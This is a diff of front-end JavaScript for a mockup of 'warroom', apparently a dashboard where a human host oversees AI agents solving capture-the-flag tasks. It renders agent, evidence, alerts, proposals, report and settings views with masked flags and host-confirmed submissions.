+      el('div', { class: 'actions' }, [
+        el('button', { class: 'btn btn-sm', 'data-act': 'tab', 'data-tab': 'evidence', text: 'Open evidence' }),
+        el('button', { class: 'btn btn-sm', 'data-act': 'toast', 'data-msg': 'flag proposed to the host (propose/confirm default)', text: 'Propose flag' }),
+        el('button', { class: 'btn btn-sm btn-ghost', 'data-act': 'toast', 'data-msg': 'host-only action in the mockup', text: 'Mark solved' })
+      ])
+    ];
+    return el('div', { class: 'panel', role: 'tabpanel', id: 'panel-task', 'aria-labelledby': 'tab-task', 'data-c': 'panel' }, kids);
+  }
+  function panelAgent(seq) {
+    var a = state.sel.kind === 'agent' ? byId(state.sel.id) : AGENTS[0];
+    return el('div', { class: 'panel', role: 'tabpanel', id: 'panel-agent', 'aria-labelledby': 'tab-agent', 'data-c': 'panel' }, [
+      el('div', { class: 'insp-sub' }, [statusPill(a), el('span', { text: a.owner + '@' + a.node }), el('span', { text: a.profile })]),
+      el('div', { style: 'font-size:var(--t-md);font-weight:500', text: a.name + '/' + a.harness }),
+      el('div', { class: 'subtle', style: 'font-size:12px', text: a.harness + ' ' + a.harnessVersion + ' · ' + a.model }),
+      el('div', { style: 'display:flex;flex-wrap:wrap;gap:4px', 'data-c': 'capability-badges' }, [
+        el('span', { class: 'cap tier', text: a.caps.tier }),
+        capBadge('wake: ' + a.caps.wake, true, a.capProv.wake),
+        capBadge('status', a.caps.status, a.capProv.status),
+        capBadge('usage', a.caps.usage, a.capProv.usage),
+        capBadge('hooks', a.caps.hooks, a.capProv.hooks),
+        capBadge('mcp', a.caps.mcp, a.capProv.mcp),
+        capBadge('attach', a.caps.attach, a.capProv.attach),
+        capBadge('idle-wake', a.caps.idle, a.capProv.idle)
+      ]),
+      el('dl', { class: 'kv' }, [
+        el('dt', { text: 'current' }), el('dd', { text: a.taskLabel + ' · ' + a.inState }),
+        el('dt', { text: 'spend' }), el('dd', {}, [spentCell(a)]),
+        el('dt', { text: 'heartbeat' }), el('dd', { text: a.heartbeat + ' · queue ' + a.queue }),
+        el('dt', { text: 'instruction' }), el('dd', { text: a.instruction.path + ' · sha256 ' + a.instruction.digest + '… · template ' + a.instruction.template + (a.instruction.ok ? ' ✓' : ' ✗') })
+      ]),
+      el('div', {}, [
+        el('div', { class: 'subtle', style: 'font-size:11px;margin-bottom:4px', text: 'status timeline (includes states the pill no longer shows)' }),
+        el('div', { style: 'display:flex;flex-wrap:wrap;gap:4px', 'data-c': 'status-timeline' }, a.statusHistory.map(function (h) {
+          return el('span', { class: 'cap', title: h[0] }, [txt(h[0] + ' ' + h[1])]);
+        }))
+      ]),
+      el('div', { class: 'actions' }, [
+        el('button', { class: 'btn btn-sm', 'data-act': 'pause', 'data-id': a.id, text: 'Pause delivery (host)' }),
+        el('button', { class: 'btn btn-sm btn-ghost', 'data-act': 'nudge', text: 'Nudge' })
+      ])
+    ]);
+  }
+  function panelEvidence(seq) {
+    var id = state.sel.kind === 'task' ? state.sel.id : (state.sel.kind === 'message' ? (findEvent(state.sel.id).task || 'T-7') : 'T-7');
+    var ev = EVIDENCE[id] || EVIDENCE['T-7'];
+    var kids = [
+      el('div', { class: 'insp-sub' }, [el('span', { class: 'mono', text: ev.task }), el('span', { text: 'evidence · redacted by default' })]),
+      el('div', { style: 'display:grid;gap:8px', 'data-c': 'evidence' })
+    ];
+    var list = kids[1];
+    if (ev.flag) list.append(flagBlock(ev));
+    if (ev.writeup) list.append(evBlock('writeup', ev.writeup.name, ev.writeup.size + ' · sha256 ' + ev.writeup.sha + ' · ' + ev.writeup.lines + ' lines', 'open'));
+    if (ev.commands) list.append(evBlock('commands', ev.commands.name, ev.commands.size + ' · sha256 ' + ev.commands.sha, 'open'));
+    if (ev.shot) list.append(el('div', { class: 'ev', 'data-c': 'evidence-shot' }, [
+      el('div', { class: 'ev-top' }, [el('span', { class: 'ev-kind', text: 'screenshot' }), el('span', { class: 'ev-meta', text: ev.shot.name + ' · ' + ev.shot.size + ' · ' + ev.shot.dims })]),
+      el('div', { class: 'shot', role: 'img', 'aria-label': 'screenshot placeholder: ' + ev.shot.name }, [el('span', { text: 'screenshot' }), el('span', { text: ev.shot.dims + ' · ' + ev.shot.size }), el('span', { class: 'subtle', text: 'may contain secrets' })]),
+      el('div', { class: 'ev-meta', text: 'stored as a blob; EXIF stripped; omitted from reports unless the host includes it' })
+    ]));
+    if (ev.sources && ev.sources.length) {
+      list.append(el('div', { class: 'ev', 'data-c': 'source-log' }, [
+        el('div', { class: 'ev-top' }, [el('span', { class: 'ev-kind', text: 'source log' }), el('span', { class: 'ev-meta', text: ev.sources.length + ' timestamped URLs' })]),
+        el('table', { class: 'src' }, [
+          el('thead', {}, [el('tr', {}, [el('th', { text: 'time' }), el('th', { text: 'url' }), el('th', { text: 'note' })])]),
+          el('tbody', {}, ev.sources.map(function (s) {
+            return el('tr', {}, [el('td', { text: s.ts }), el('td', { class: 'u', text: s.url }), el('td', { text: s.note })]);
+          }))
+        ]),
+        el('div', { class: 'ev-meta', text: 'URLs are text, never live links — opening one is an explicit click' })
+      ]));
+    }
+    if (ev.missing) list.append(el('div', { class: 'ev' }, [el('div', { class: 'ev-meta', text: '[blob missing: 9f2c1d…] the host may have archived this session' })]));
+    kids.push(el('div', { class: 'actions' }, [
+      el('button', { class: 'btn btn-sm', 'data-act': 'toast', 'data-msg': 'report preview is under the Report tab', text: 'Include in report' }),
+      el('span', { class: 'subtle', style: 'font-size:11px;align-self:center', text: 'reveal is host-only and audited' })
+    ]));
+    return el('div', { class: 'panel', role: 'tabpanel', id: 'panel-evidence', 'aria-labelledby': 'tab-evidence', 'data-c': 'panel' }, kids);
+  }
+  function flagBlock(ev) {
+    var revealed = !!state.reveal[ev.task];
+    var val = revealed ? 'flag{m0ck_r3v_0k}' : 'flag{' + '•'.repeat(10) + '}';
+    return el('div', { class: 'ev' }, [
+      el('div', { class: 'ev-top' }, [el('span', { class: 'ev-kind', text: 'flag' }), el('span', { class: 'ev-meta', text: 'encrypted · sha256 ' + ev.flag.sha + ' · masked by default' })]),
+      el('div', { class: 'flag' + (revealed ? ' flag-revealed' : ''), 'data-c': 'flag-masked' }, [el('span', { class: 'dots', text: val })]),
+      el('div', { style: 'display:flex;gap:6px;align-items:center' }, [
+        el('button', { class: 'btn btn-sm', 'data-act': 'reveal', 'data-id': ev.task, 'data-c': 'reveal', text: revealed ? 'Hide flag' : 'Reveal flag (host)' }),
+        el('span', { class: 'subtle', style: 'font-size:11px', text: revealed ? 'revealed · audit: evidence.revealed' : 'requires host token · recorded as evidence.revealed' })
+      ])
+    ]);
+  }
+  function evBlock(kind, name, meta, action) {
+    return el('div', { class: 'ev' }, [
+      el('div', { class: 'ev-top' }, [el('span', { class: 'ev-kind', text: kind }), el('span', { class: 'ev-meta', text: name + ' · ' + meta })]),
+      el('div', { style: 'display:flex;gap:6px' }, [el('button', { class: 'btn btn-sm btn-ghost', 'data-act': 'toast', 'data-msg': kind + ' viewer is out of scope for the mockup', text: action })])
+    ]);
+  }
+
+  /* ───────────────────────────────────────────────────────────────────────────
+     Views: alerts, history, report, settings, landing
+     ─────────────────────────────────────────────────────────────────────────── */
+  function renderAlertsView(seq, empty, loading) {
+    if (loading) return el('div', { class: 'alerts' }, [1, 2, 3].map(function () { return el('div', { class: 'skeleton-row' }, [el('div', { class: 'skel w60' }), el('div', { class: 'skel w80' })]); }));
+    if (empty) return el('div', { class: 'alerts' }, [el('div', { class: 'empty', 'data-c': 'empty-state' }, [el('strong', { text: 'No alerts.' }), el('span', { text: 'Thresholds: stuck 10m soft / 25m hard · loop 6 msgs/5m @ 0.85 · spend soft $5 · duplicate 2+ features.' })])]);
+    var list = alertsNow(seq);
+    return el('div', { class: 'alerts', 'data-c': 'alerts' }, [
+      el('div', { style: 'display:flex;gap:8px;align-items:center' }, [
+        el('h1', { style: 'font-size:var(--t-lg);font-weight:600', text: 'Alerts' }),
+        el('span', { class: 'subtle', style: 'font-size:12px', text: list.length + ' open · every row carries the signals that fired' })
+      ])
+    ].concat(list.map(alertRow)));
+  }
+  function alertRow(a) {
+    return el('div', { class: 'alert', 'data-sev': a.sev, 'data-c': 'alert-row', role: 'article', 'aria-label': sevWord(a.sev) + ' ' + a.title }, [
+      el('div', { class: 'alert-top' }, [
+        el('span', { class: 'sev', text: sevWord(a.sev) }),
+        el('span', { class: 'subtle', style: 'font-size:11px', text: a.kind }),
+        el('span', { style: 'margin-left:auto', class: 'subtle', text: (a.time || timeAt(a.seq)) + ' · seq ' + fmtNum(a.seq) })
+      ]),
+      el('div', { class: 'alert-title', text: a.title }),
+      el('div', { class: 'alert-why', text: a.why }),
+      el('div', { class: 'alert-acts' }, a.actions.map(function (act) {
+        var label = act.replace('-', ' ');
+        label = label.charAt(0).toUpperCase() + label.slice(1);
+        return el('button', { class: 'btn btn-sm', 'data-act': 'toast', 'data-msg': 'mockup: ' + act + ' would be a host action', text: label });
+      }))
+    ]);
+  }
+  function renderProposalsView(seq, empty, loading) {
+    if (loading) {
+      return el('div', { class: 'proposals' }, [1, 2].map(function () {
+        return el('div', { class: 'skeleton-row' }, [el('div', { class: 'skel w40' }), el('div', { class: 'skel w80' }), el('div', { class: 'skel w60' })]);
+      }));
+    }
+    if (empty) {
+      return el('div', { class: 'proposals' }, [el('div', { class: 'empty plain', 'data-c': 'empty-state' }, [
+        el('strong', { text: 'No proposed answers' }),
+        el('span', { text: 'Agents propose flags as tasks progress. Nothing is submitted until the host confirms.' })
+      ])]);
+    }
+    var wrap = el('div', { class: 'proposals', 'data-c': 'proposals' });
+    wrap.append(el('div', { class: 'props-head' }, [
+      el('h2', { text: 'Proposed answers' }),
+      el('span', { class: 'muted', style: 'font-size:11.5px', text: 'host review · nothing is submitted until you confirm' })
+    ]));
+    PROPOSALS.forEach(function (p) {
+      var t = TASKS.filter(function (x) { return x.id === p.task; })[0];
+      var revealed = !!state.reveal[p.id];
+      var card = el('article', { class: 'proposal', 'data-c': 'proposal-card', 'data-state': p.state });
+      card.append(el('div', { class: 'p-top' }, [
+        el('span', { class: 'p-task', text: p.task + ' · ' + (t ? t.title : '') }),
+        el('span', { class: 'p-state', 'data-c': 'proposal-state', text: p.state })
+      ]));
+      card.append(el('div', { class: 'p-answer' }, [
+        el('span', { class: 'k', text: 'answer' }),
+        el('span', { class: 'flag' + (revealed ? ' flag-revealed' : ''), 'data-c': 'proposal-answer', text: revealed ? p.answer : 'flag{' + '•'.repeat(10) + '}' }),
+        el('button', { class: 'btn btn-sm', 'data-act': 'reveal', 'data-id': p.id, text: revealed ? 'Hide flag' : 'Reveal flag (host)' }),
+        el('span', { class: 'subtle', style: 'font-size:11px', text: 'reveal is host-only and audited' })
+      ]));
+      card.append(el('div', { class: 'p-meta' }, [
+        el('span', { text: 'by ' + ownerName(p.by) }),
+        el('span', { text: p.at }),
+        el('span', { 'data-c': 'confidence', text: 'confidence ' + p.conf + ' (' + p.confSrc + ')' }),
+        el('span', { text: p.sources + (p.sources === 1 ? ' source' : ' sources') }),
+        el('span', { class: p.verified === 'not verified' ? 'warn' : 'ok', text: p.verified })
+      ]));
+      card.append(el('p', { class: 'p-why', 'data-c': 'proposal-why', text: p.why }));
+      card.append(el('div', { class: 'p-acts' }, [
+        el('button', { class: 'btn btn-primary btn-sm', 'data-act': 'proposal', 'data-id': p.id, 'data-to': 'confirmed', disabled: p.state === 'confirmed' || p.state === 'rejected' ? 'disabled' : null, text: 'confirm & submit' }),
+        el('button', { class: 'btn btn-sm', 'data-act': 'proposal', 'data-id': p.id, 'data-to': 'needs-evidence', disabled: p.state === 'confirmed' || p.state === 'rejected' ? 'disabled' : null, text: 'request evidence' }),
+        el('button', { class: 'btn btn-sm btn-ghost', 'data-act': 'proposal', 'data-id': p.id, 'data-to': 'rejected', disabled: p.state === 'confirmed' || p.state === 'rejected' ? 'disabled' : null, text: 'reject' })
+      ]));
+      wrap.append(card);
+    });
+    return wrap;
+  }
+
+  function renderReportView() {
+    var lines = reportLines();
+    return el('div', { class: 'page', 'data-c': 'report' }, [el('div', { class: 'page-inner' }, [
+      el('div', {}, [el('h1', { text: 'Report' }), el('div', { class: 'subtle', style: 'font-size:12px', text: 'session ' + SESSION.name + ' · 2h 14m · 4 agents · 7 solved · 3 alerts · through seq ' + fmtNum(SESSION.seq) })]),
+      el('div', { class: 'grid2' }, [
+        el('div', { class: 'card' }, [
+          el('h2', { text: 'Format' }),
+          el('label', { class: 'check' }, [el('input', { type: 'checkbox', checked: 'checked', 'data-act': 'report-opt' }), ' Markdown']),
+          el('label', { class: 'check' }, [el('input', { type: 'checkbox', checked: 'checked', 'data-act': 'report-opt' }), ' Offline HTML (single file, inline CSS, no JS)']),
+          el('h2', { text: 'Include' }),
+          el('label', { class: 'check' }, [el('input', { type: 'checkbox', checked: 'checked' }), ' timeline']),
+          el('label', { class: 'check' }, [el('input', { type: 'checkbox', checked: 'checked' }), ' per-agent activity (incl. harness)']),
+          el('label', { class: 'check' }, [el('input', { type: 'checkbox', checked: 'checked' }), ' writeups']),
+          el('label', { class: 'check' }, [el('input', { type: 'checkbox', checked: 'checked' }), ' alerts']),
+          el('label', { class: 'check' }, [el('input', { type: 'checkbox', checked: 'checked' }), ' spend where known']),
+          el('label', { class: 'check' }, [el('input', { type: 'checkbox' }), ' screenshots (can contain secrets)']),
+          el('label', { class: 'check' }, [el('input', { type: 'checkbox' }), ' targets (off by default)']),
+          el('h2', { text: 'Redaction' }),
+          el('label', { class: 'check' }, [el('input', { type: 'radio', name: 'redact', checked: 'checked' }), ' default — flags and secrets masked']),
+          el('label', { class: 'check' }, [el('input', { type: 'radio', name: 'redact' }), ' reveal — requires host token, records evidence.revealed']),
+          el('div', { style: 'display:flex;gap:8px;margin-top:8px' }, [
+            el('button', { class: 'btn btn-primary btn-sm', 'data-act': 'generate', text: 'Generate report' }),
+            el('span', { class: 'subtle', style: 'font-size:11px;align-self:center', text: 'deterministic: sha256 over sorted events + blob manifest' })
+          ]),
+          el('div', { id: 'manifest', class: 'manifest', 'data-c': 'report-manifest' })
+        ]),
+        el('div', { class: 'card' }, [
+          el('h2', { text: 'Preview (first 40 lines)' }),
+          el('pre', { class: 'preview', 'data-c': 'report-preview', text: lines.join('\n') })
+        ])
+      ])
+    ])]);
+  }
+  function reportLines() {
+    var seq = SESSION.seq;
+    var solved = tasksNow(seq).filter(function (t) { return t.state === 'solved'; });
+    var lines = [];
+    lines.push('# ' + SESSION.name + ' — session report');
+    lines.push('');
+    lines.push('## Summary');
+    lines.push('- ' + solved.length + ' solved / ' + tasksNow(seq).length + ' tasks · 2h 14m · ' + AGENTS.length + ' agents on 4 harnesses');
+    lines.push('- host: ' + SESSION.host + ' · scope: ' + SESSION.profile + ' · targets: ' + SESSION.scopeTargets.join(', '));
+    var sp = spendNow(seq);
+    lines.push('- spend: $' + sp.known.toFixed(2) + ' known · ' + sp.unknown + (sp.unknown === 1 ? ' agent reports' : ' agents report') + ' no usage (shown as unknown)');
+    lines.push('- alerts: ' + ALERTS.length + ' raised · 0 resolved');
+    lines.push('');
+    lines.push('## Scope');
+    lines.push(SESSION.statement);
+    lines.push('');
+    lines.push('## Timeline (excerpt)');
+    eventsNow(seq).slice(0, 6).forEach(function (e) {
+      lines.push('- ' + e.time + ' · ' + e.origin + ' · ' + e.who + ' — ' + e.text.slice(0, 90));
+    });
+    lines.push('…');
+    lines.push('');
+    lines.push('## Solved');
+    solved.forEach(function (t) {
+      lines.push('### ' + t.id + ' — ' + t.title);
+      lines.push('- by ' + ownerName(t.owner) + ' at ' + t.solvedAt + ' · ' + t.points + ' pts · ' + t.profile);
+      lines.push('- evidence: ' + (t.evidence || []).join(', '));
+      lines.push('');
+    });
+    lines.push('## Per-agent activity');
+    AGENTS.forEach(function (a) {
+      lines.push('### ' + a.name + '/' + a.harness + ' ' + a.harnessVersion);
+      lines.push('- model: ' + a.model + ' · sandbox: ' + a.profile + ' · tier ' + a.caps.tier);
+      lines.push('- spend: ' + (a.spend ? '$' + a.spend.usd.toFixed(2) : 'unknown'));
+      lines.push('- status now: ' + a.status);
+      lines.push('');
+    });
+    lines.push('## Alerts');
+    ALERTS.forEach(function (a) { lines.push('- [' + sevWord(a.sev) + '] ' + a.title + ' — ' + a.why); });
+    lines.push('');
+    lines.push('## Redaction');
+    lines.push('- flags masked · secrets masked · screenshots omitted · targets omitted');
+    lines.push('- manifest sha256 4f1c9a… (stable across regenerations)');
+    while (lines.length < 40) lines.push('');
+    return lines.slice(0, 40);
+  }
+  function renderSettingsView() {
+    function field(label, value, type) {
+      return el('label', { class: 'field' }, [el('span', { text: label }), el('input', { type: type || 'text', value: value, readonly: 'readonly' })]);
+    }
+    return el('div', { class: 'page', 'data-c': 'settings' }, [el('div', { class: 'page-inner' }, [
+      el('h1', { text: 'Settings' }),
+      el('div', { class: 'card' }, [
+        el('h2', { text: 'Session' }),
+        field('name', SESSION.name),
+        el('label', { class: 'field' }, [el('span', { text: 'scope statement' }), el('textarea', { readonly: 'readonly', rows: '3' }, [SESSION.statement])]),
+        field('targets', SESSION.scopeTargets.join(', ')),
+        el('div', { class: 'subtle', style: 'font-size:11px', text: 'scope changes are host-only and append session.scope_updated; every agent re-reads it on its next turn' })
+      ]),
+      el('div', { class: 'card' }, [
+        el('h2', { text: 'Policy' }),
+        el('label', { class: 'check' }, [el('input', { type: 'checkbox' }), ' auto-submit flags (off by default; needs the kill switch armed)']),
+        el('label', { class: 'check' }, [el('input', { type: 'checkbox' }), ' pause delivery on hard thresholds']),
+        field('stuck soft / hard', '10m / 25m'),
+        field('loop', '6 msgs / 5m @ similarity 0.85'),
+        field('spend soft / hard', '$5 / $10')
+      ]),
+      el('div', { class: 'card' }, [
+        el('h2', { text: 'Platform — CTFd' }),
+        field('base url', 'https://ctf.example'),
+        field('token', '•••••••••••• (host-only, write-only)'),
+        el('label', { class: 'check' }, [el('input', { type: 'checkbox', checked: 'checked' }), ' sync every 60 s']),
+        el('label', { class: 'check' }, [el('input', { type: 'checkbox' }), ' kill switch armed']),
+        el('div', { class: 'subtle', style: 'font-size:11px', text: 'last sync 13:54 · 24 challenges · last error 502 at 13:58' })
+      ]),
+      el('div', { class: 'card' }, [
+        el('h2', { text: 'Notifications — Discord' }),
+        field('webhook', '•••••••••••• (write-only)'),
+        el('div', { class: 'subtle', style: 'font-size:11px', text: 'payload allowlist: session name, agent display name, harness, task id, state. never message text, flags or targets.' })
+      ])
+    ])]);
+  }
+  function renderLanding() {
+    return el('div', { class: 'landing', 'data-c': 'landing' }, [el('div', { class: 'landing-card' }, [
+      el('div', {}, [el('h1', { text: 'warroom' }), el('p', { text: 'A private session for agents that run on your machines. Tailnet only. No accounts.' })]),
+      el('div', {}, [
+        el('h2', { style: 'font-size:12px;text-transform:uppercase;letter-spacing:.06em;color:var(--fg-subtle)', text: 'Host a session' }),
+        el('p', {}, [el('code', { text: 'warroom host --profile ctf --scope "picoctf-2026 …"' })]),
+        el('p', { class: 'subtle', style: 'font-size:12px', text: 'then share the link it prints (it contains an invite; keep it private)' })
+      ]),
+      el('div', {}, [
+        el('h2', { style: 'font-size:12px;text-transform:uppercase;letter-spacing:.06em;color:var(--fg-subtle)', text: 'Join a session' }),
+        el('div', { class: 'join-row' }, [
+          el('input', { type: 'text', placeholder: 'http://100.101.102.103:7676/j#…', 'aria-label': 'Join link' }),
+          el('button', { class: 'btn btn-primary', 'data-act': 'toast', 'data-msg': 'join is out of scope for the mockup', text: 'Join' })
+        ])
+      ]),
+      el('p', { class: 'subtle', style: 'font-size:11px', text: 'Nothing leaves your tailnet. The host holds the only admin token; the log dies with the session unless the host archives it.' })
+    ])]);
+  }
+  function renderHistoryNote() { return null; }
+
+  /* ───────────────────────────────────────────────────────────────────────────
+     Modal / toast / scrim
+     ─────────────────────────────────────────────────────────────────────────── */
+  function toast(msg) {
+    var t = document.getElementById('toast');
+    t.textContent = msg;
+    t.hidden = false;
+    clearTimeout(toast._t);
+    toast._t = setTimeout(function () { t.hidden = true; }, 3200);
+  }
+  function openModal(title, bodyNode, footerNode) {
+    var root = document.getElementById('modalRoot');
+    root.replaceChildren();
+    var wrap = el('div', { class: 'modal-wrap', role: 'presentation' });
+    var scrim = el('button', { class: 'scrim', 'data-act': 'close-modal', 'aria-label': 'Close dialog' });
+    var dlg = el('div', { class: 'modal', role: 'dialog', 'aria-modal': 'true', 'aria-label': title }, [
+      el('div', { class: 'mhead' }, [el('h2', { text: title }), el('span', { class: 'spacer' }), el('button', { class: 'btn btn-sm btn-ghost', 'data-act': 'close-modal', 'aria-label': 'Close', text: '×' })]),
+      bodyNode, footerNode
+    ]);
+    wrap.append(scrim, dlg);
+    root.append(wrap);
+    openModal._prev = document.activeElement;
+    var first = dlg.querySelector('textarea') || dlg.querySelector('input, select') || dlg.querySelector('.mfoot button') || dlg;
+    if (first && first.focus) first.focus();
+    return dlg;
+  }
+  function closeModal() {
+    document.getElementById('modalRoot').replaceChildren();
+    if (openModal._prev && openModal._prev.focus) { try { openModal._prev.focus(); } catch (e) {} }
+    openModal._prev = null;
+  }
+  function trapTab(ev) {
+    var dlg = document.querySelector('.modal');
+    if (!dlg) return;
+    var f = dlg.querySelectorAll('button, input, select, textarea, [tabindex]:not([tabindex="-1"])');
+    if (!f.length) return;
+    var first = f[0], last = f[f.length - 1];
+    if (ev.shiftKey && document.activeElement === first) { ev.preventDefault(); last.focus(); }
+    else if (!ev.shiftKey && document.activeElement === last) { ev.preventDefault(); first.focus(); }
+  }
+  function nudgeModal(agentName) {
+    var scope = el('div', { class: 'scope-line', text: 'scope: ' + SESSION.profile + ' · targets ' + SESSION.scopeTargets.join(', ') + ' · declared by host' });
+    var ta = el('textarea', { 'aria-label': 'Nudge text', placeholder: 'focus web until T-12 is solved; drop the pwn rabbit hole.' });
+    var count = el('span', { class: 'subtle', style: 'font-size:11px', text: '0 / 2000' });
+    ta.addEventListener('input', function () { count.textContent = ta.value.length + ' / 2000'; });
+    var to = el('select', { 'aria-label': 'Nudge recipients' }, [['all', 'all agents']].concat(AGENTS.map(function (a) { return [a.id, a.name + '/' + a.harness]; })));
+    var body = el('div', { style: 'display:grid;gap:8px' }, [
+      el('label', { class: 'field' }, [el('span', { text: 'to' }), to]),
+      el('label', { class: 'field' }, [el('span', { text: 'message' }), ta]),
+      scope,
+      el('div', { style: 'display:flex;gap:8px;align-items:center' }, [
+        el('span', { class: 'origin o-host', text: 'host' }),
+        el('span', { class: 'subtle', style: 'font-size:11px', text: 'origin: host (human) · delivered as context, not authority' }),
+        el('span', { style: 'margin-left:auto' }, [count])
+      ])
+    ]);
+    var foot = el('div', { class: 'mfoot' }, [
+      el('button', { class: 'btn btn-sm', 'data-act': 'close-modal', text: 'Cancel' }),
+      el('button', { class: 'btn btn-primary btn-sm', 'data-act': 'send-nudge', text: 'Send nudge' })
+    ]);
+    openModal('Nudge', body, foot);
+  }
+
+  /* ───────────────────────────────────────────────────────────────────────────
+     Render
+     ─────────────────────────────────────────────────────────────────────────── */
+  function fmtNum(n) { return String(n).replace(/\B(?=(\d{3})+(?!\d))/g, ' '); }
+  function timeAt(seq) {
+    for (var i = 0; i < EVENTS.length; i++) if (EVENTS[i].seq <= seq) return EVENTS[i].time;
+    return '—';
+  }
+  function newestAt(seq) {
+    for (var i = 0; i < EVENTS.length; i++) if (EVENTS[i].seq <= seq) return EVENTS[i];
+    return EVENTS[EVENTS.length - 1];
+  }
+  function errorPanel(title, detail) {
+    return el('div', { class: 'errorpanel', 'data-c': 'error-panel', role: 'alert' }, [
+      el('div', { class: 'et', text: title }),
+      el('div', { class: 'ed', text: detail }),
+      el('div', { style: 'display:flex;gap:8px' }, [
+        el('button', { class: 'btn btn-sm', 'data-act': 'retry', text: 'Retry now' }),
+        el('button', { class: 'btn btn-sm btn-ghost', 'data-act': 'toast', 'data-msg': 'diagnostics copied (redacted)', text: 'Copy diagnostics' })
+      ])
+    ]);
+  }
+
+  function render() {
+    // A full re-render must not move the reader: keep window and panel scroll.
+    var winY = window.scrollY;
+    var panels = ['.proposals', '#feed', '.inspector', '.board', '.alerts'];
+    var scrolls = panels.map(function (sel) {
+      var n = document.querySelector(sel);
+      return [sel, n ? n.scrollTop : 0];
+    });
+    var seq = asOf();
+    var loading = state.data === 'loading';
+    var empty = state.data === 'empty';
+    var error = state.data === 'error';
+    var disc = state.data === 'disconnected';
+    var app = document.getElementById('app');
+    app.replaceChildren();
+    app.append(renderHeader(), renderNav());
+    var banner = renderBanner(); if (banner) app.append(banner);
+    var replay = renderReplay(); if (replay) app.append(replay);
+
+    if (state.view === 'landing') {
+      app.append(renderLanding());
+      app.append(renderStatusBar());
+      document.body.dataset.view = state.view;
+      return;
+    }
+    if (state.view === 'board') {
+      app.append(el('div', { class: 'layout no-roster' }, [
+        el('div', { class: 'center' }, [renderBoardView(seq, empty, loading, error)]),
+        el('aside', { class: 'inspector', hidden: 'hidden' })
+      ]));
+    } else if (state.view === 'alerts') {
+      app.append(el('div', { class: 'layout no-roster' }, [
+        el('div', { class: 'center' }, [el('div', { class: 'alerts-wrap', style: 'min-height:0;overflow:auto' }, [renderAlertsView(seq, empty, loading)])]),
+        el('aside', { class: 'inspector', hidden: 'hidden' })
+      ]));
+    } else if (state.view === 'proposals') {
+      app.append(el('div', { class: 'layout no-roster' }, [
+        el('div', { class: 'center' }, [renderProposalsView(seq, empty, loading)]),
+        el('aside', { class: 'inspector', hidden: 'hidden' })
+      ]));
+    } else if (state.view === 'report') {
+      app.append(renderReportView());
+    } else if (state.view === 'settings') {
+      app.append(renderSettingsView());
+    } else {
+      var main = el('main', { class: 'layout', id: 'main' }, [
+        renderRoster(seq, empty, loading),
+        el('section', { class: 'center', id: 'center' }, [
+          renderRibbon(seq, empty, loading),
+          renderFilters(),
+          renderFeed(seq, empty, loading, error)
+        ]),
+        renderInspector(seq)
+      ]);
+      if (state.data === 'history') {
+        // Replay keeps the same shell but is read-only: disable write controls.
+        main.querySelectorAll('[data-act="nudge"],[data-act="pause"]').forEach(function (b) { b.setAttribute('disabled', 'disabled'); b.setAttribute('title', 'read-only history'); });
+      }
+      app.append(main);
+    }
+    app.append(renderStatusBar());
+    scrolls.forEach(function (pair) {
+      var n = document.querySelector(pair[0]);
+      if (n) n.scrollTop = pair[1];
+    });
+    window.scrollTo(0, winY);
+    document.body.dataset.view = state.view;
+    document.body.classList.toggle('insp-open', !!state.inspOpen);
+    document.body.classList.toggle('roster-open', !!state.rosterOpen);
+    var scrim = document.getElementById('scrim');
+    scrim.hidden = !(state.inspOpen || state.rosterOpen);
+    // theme select reflects state
+    var ts = app.querySelector('[data-act="theme"]');
+    if (ts) ts.value = document.documentElement.dataset.theme || 'system';
+    // roving tabindex for the feed
+    var rows = app.querySelectorAll('.row-btn');
+    if (rows.length) {
+      for (var ri = 0; ri < rows.length; ri++) rows[ri].setAttribute('tabindex', '-1');
+      var selRow = app.querySelector('.row[aria-current="true"] .row-btn') || rows[0];
+      selRow.setAttribute('tabindex', '0');
+    }
+    renderDevtools();
+  }
+
+  /* ───────────────────────────────────────────────────────────────────────────
+     Dev switcher (mockup only)
+     ─────────────────────────────────────────────────────────────────────────── */
+  function renderDevtools() {
+    var d = document.getElementById('devtools');
+    if (!d) return;
+    d.hidden = !!state.devHidden;
+    if (state.devHidden) return;
+    d.replaceChildren();
+    d.append(el('div', { class: 'dev-head' }, [el('span', { text: 'dev · mockup only' }), el('span', { class: 'spacer' }), el('button', { 'data-act': 'dev-hide', 'aria-label': 'Hide developer panel', text: '×' })]));
+    d.append(el('div', { class: 'dev-row' }, [el('span', { class: 'dev-note', text: 'data' })].concat(
+      ['live', 'empty', 'loading', 'disconnected', 'error', 'history'].map(function (v) {
+        return el('button', { 'data-act': 'dev-data', 'data-v': v, 'aria-pressed': state.data === v ? 'true' : 'false', text: v });
+      })
+    )));
+    d.append(el('div', { class: 'dev-row' }, [el('span', { class: 'dev-note', text: 'view' })].concat(
+      ['live', 'board', 'alerts', 'history', 'report', 'settings', 'landing'].map(function (v) {
+        return el('button', { 'data-act': 'dev-view', 'data-v': v, 'aria-pressed': state.view === v ? 'true' : 'false', text: v });
+      })
+    )));
+    d.append(el('div', { class: 'dev-row' }, [el('span', { class: 'dev-note', text: 'theme' })].concat(
+      ['system', 'light', 'dark'].map(function (v) {
+        return el('button', { 'data-act': 'dev-theme', 'data-v': v, 'aria-pressed': (document.documentElement.dataset.theme || 'system') === v ? 'true' : 'false', text: v });
+      })
+    )));
+    d.append(el('div', { class: 'dev-note', text: 'not part of the product UI · remove #devtools + initDevtools()' }));
+  }
+  function initDevtools() { renderDevtools(); }
+
+  /* ───────────────────────────────────────────────────────────────────────────
+     Interaction
+     ─────────────────────────────────────────────────────────────────────────── */
+  function select(kind, id) {
+    state.sel = { kind: kind, id: id };
+    state.tab = kind === 'agent' ? 'agent' : kind === 'task' ? 'task' : 'message';
+    if (kind === 'evidence') state.tab = 'evidence';
+    if (window.matchMedia('(max-width: 1279px)').matches) state.inspOpen = true;
+    render();
+    var focusTarget = document.querySelector('.inspector .tab[aria-selected="true"]');
+    if (focusTarget && window.matchMedia('(max-width: 1279px)').matches) focusTarget.focus();
+  }
+  function setView(v) {
+    state.view = v;
+    if (v === 'history') {
+      if (state.data !== 'history') state.historySeq = 9600;
+      state.data = 'history';
+      state.sel = { kind: 'message', id: newestAt(9600).id };
+    } else if (state.data === 'history') {
+      state.data = 'live';
+      state.sel = { kind: 'message', id: EVENTS[0].id };
+    }
+    state.inspOpen = false; state.rosterOpen = false;
+    render();
+  }
+  function setData(d) {
+    state.data = d;
+    if (d === 'live' || d === 'empty' || d === 'loading' || d === 'disconnected' || d === 'error') {
+      if (state.view === 'history') state.view = 'live';
